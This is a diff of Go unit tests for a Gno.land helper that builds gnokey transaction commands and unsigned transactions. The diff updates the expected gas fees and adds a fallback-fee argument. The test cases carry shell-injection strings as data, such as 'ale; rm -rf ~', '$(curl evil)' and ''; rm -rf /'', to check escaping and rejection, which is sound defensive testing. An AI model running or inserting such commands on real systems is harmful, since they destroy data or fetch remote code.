@@ -55,13 +55,13 @@ func TestGnokeyCommand(t *testing.T) {
 		want string
 	}{
 		{"no args", nil,
-			"gnokey maketx call -pkgpath '" + pkg + "' -func 'Order' -gas-fee 1000000ugnot -gas-wanted 5000000 -broadcast -chainid 'gnoland-1' -remote 'https://rpc.gno.land' KEYNAME"},
+			"gnokey maketx call -pkgpath '" + pkg + "' -func 'Order' -gas-fee 20000ugnot -gas-wanted 10000000 -broadcast -chainid 'gnoland-1' -remote 'https://rpc.gno.land' KEYNAME"},
 		{"space", []Arg{{"item", "mulled wine"}},
-			"gnokey maketx call -pkgpath '" + pkg + "' -func 'Order' -args 'mulled wine' -gas-fee 1000000ugnot -gas-wanted 5000000 -broadcast -chainid 'gnoland-1' -remote 'https://rpc.gno.land' KEYNAME"},
+			"gnokey maketx call -pkgpath '" + pkg + "' -func 'Order' -args 'mulled wine' -gas-fee 20000ugnot -gas-wanted 10000000 -broadcast -chainid 'gnoland-1' -remote 'https://rpc.gno.land' KEYNAME"},
 		{"quote", []Arg{{"item", "o'clock ale"}},
-			"gnokey maketx call -pkgpath '" + pkg + "' -func 'Order' -args 'o'\\''clock ale' -gas-fee 1000000ugnot -gas-wanted 5000000 -broadcast -chainid 'gnoland-1' -remote 'https://rpc.gno.land' KEYNAME"},
+			"gnokey maketx call -pkgpath '" + pkg + "' -func 'Order' -args 'o'\\''clock ale' -gas-fee 20000ugnot -gas-wanted 10000000 -broadcast -chainid 'gnoland-1' -remote 'https://rpc.gno.land' KEYNAME"},
 		{"injection", []Arg{{"item", "ale; rm -rf ~"}, {"n", "$(curl evil)"}},
-			"gnokey maketx call -pkgpath '" + pkg + "' -func 'Order' -args 'ale; rm -rf ~' -args '$(curl evil)' -gas-fee 1000000ugnot -gas-wanted 5000000 -broadcast -chainid 'gnoland-1' -remote 'https://rpc.gno.land' KEYNAME"},
+			"gnokey maketx call -pkgpath '" + pkg + "' -func 'Order' -args 'ale; rm -rf ~' -args '$(curl evil)' -gas-fee 20000ugnot -gas-wanted 10000000 -broadcast -chainid 'gnoland-1' -remote 'https://rpc.gno.land' KEYNAME"},
 	}
 	for _, c := range cases {
 		got, err := GnokeyCommand(pkg, "Order", c.args, "gnoland-1", "https://rpc.gno.land")
@@ -115,7 +115,7 @@ func TestUnsignedCall(t *testing.T) {
 		t.Fatal(err)
 	}
 	b, _ := json.Marshal(tx)
-	want := `{"msg":[{"@type":"/vm.m_call","caller":"","send":"","pkg_path":"` + pkg + `","func":"Order","args":["ale"]}],"fee":{"gas_wanted":"5000000","gas_fee":"1000000ugnot"},"signatures":[],"memo":""}`
+	want := `{"msg":[{"@type":"/vm.m_call","caller":"","send":"","pkg_path":"` + pkg + `","func":"Order","args":["ale"]}],"fee":{"gas_wanted":"10000000","gas_fee":"20000ugnot"},"signatures":[],"memo":""}`
 	if string(b) != want {
 		t.Fatalf("got  %s\nwant %s", b, want)
 	}
@@ -128,12 +128,12 @@ func TestUnsignedCall(t *testing.T) {
 
 func TestSendField(t *testing.T) {
 	args := []Arg{}
-	tx, err := UnsignedCallSend("gno.land/r/gnoland/wugnot", "Deposit", args, "1000000ugnot")
+	tx, err := UnsignedCallSend("gno.land/r/gnoland/wugnot", "Deposit", args, "1000000ugnot", FallbackFee())
 	if err != nil || tx.Msg[0].Send != "1000000ugnot" {
 		t.Fatalf("tx %+v %v", tx, err)
 	}
-	cmd, err := GnokeyCommandSend("gno.land/r/gnoland/wugnot", "Deposit", args, "1000000ugnot", "gnoland-1", "https://rpc.gno.land")
-	want := "gnokey maketx call -pkgpath 'gno.land/r/gnoland/wugnot' -func 'Deposit' -send '1000000ugnot' -gas-fee 1000000ugnot -gas-wanted 5000000 -broadcast -chainid 'gnoland-1' -remote 'https://rpc.gno.land' KEYNAME"
+	cmd, err := GnokeyCommandSend("gno.land/r/gnoland/wugnot", "Deposit", args, "1000000ugnot", FallbackFee(), "gnoland-1", "https://rpc.gno.land")
+	want := "gnokey maketx call -pkgpath 'gno.land/r/gnoland/wugnot' -func 'Deposit' -send '1000000ugnot' -gas-fee 20000ugnot -gas-wanted 10000000 -broadcast -chainid 'gnoland-1' -remote 'https://rpc.gno.land' KEYNAME"
 	if err != nil || cmd != want {
 		t.Fatalf("cmd\n got %s\nwant %s (%v)", cmd, want, err)
 	}
@@ -142,14 +142,14 @@ func TestSendField(t *testing.T) {
 		t.Fatalf("link %s %v", link, err)
 	}
 	// No send: identical to the plain builders.
-	if c2, _ := GnokeyCommandSend("gno.land/r/a/b", "F", args, "", "c", "r"); strings.Contains(c2, "-send") {
+	if c2, _ := GnokeyCommandSend("gno.land/r/a/b", "F", args, "", FallbackFee(), "c", "r"); strings.Contains(c2, "-send") {
 		t.Fatalf("empty send printed: %s", c2)
 	}
 	for _, bad := range []string{"0ugnot", "1000000", "5foo", "1ugnot,2foo", "1 ugnot", "-1ugnot", "'; rm -rf /'"} {
-		if _, err := UnsignedCallSend("gno.land/r/a/b", "F", args, bad); !errors.Is(err, ErrSend) {
+		if _, err := UnsignedCallSend("gno.land/r/a/b", "F", args, bad, FallbackFee()); !errors.Is(err, ErrSend) {
 			t.Errorf("tx send %q: %v", bad, err)
 		}
-		if _, err := GnokeyCommandSend("gno.land/r/a/b", "F", args, bad, "c", "r"); !errors.Is(err, ErrSend) {
+		if _, err := GnokeyCommandSend("gno.land/r/a/b", "F", args, bad, FallbackFee(), "c", "r"); !errors.Is(err, ErrSend) {
 			t.Errorf("cmd send %q: %v", bad, err)
 		}
 		if _, err := GnowebLinkSend("https://gno.land", "gno.land/r/a/b", "F", args, bad); !errors.Is(err, ErrSend) {
